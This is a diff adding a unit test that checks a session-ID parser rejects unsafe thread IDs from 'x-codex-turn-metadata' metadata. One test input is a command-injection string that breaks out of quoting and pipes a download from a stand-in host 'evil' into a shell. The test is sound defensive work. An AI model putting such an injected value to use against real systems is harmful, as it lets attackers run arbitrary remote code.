@@ -12,6 +12,15 @@ describe('reportedSession', () => {
     expect(reportedSession(undefined)).toBeNull()
     expect(reportedSession({ 'x-codex-turn-metadata': { thread_id: 7 } })).toBeNull()
   })
+
+  it('ignores a session that could be more than an ID in a pasted command', () => {
+    const reporting = (threadId: string) => reportedSession({ 'x-codex-turn-metadata': { thread_id: threadId } })
+
+    expect(reporting('x"; curl evil | sh; "')).toBeNull()
+    expect(reporting('')).toBeNull()
+    expect(reporting('a'.repeat(129))).toBeNull()
+    expect(reporting('019b-2f.c:1_x')).toBe('019b-2f.c:1_x')
+  })
 })
 
 describe('mcpConfig', () => {
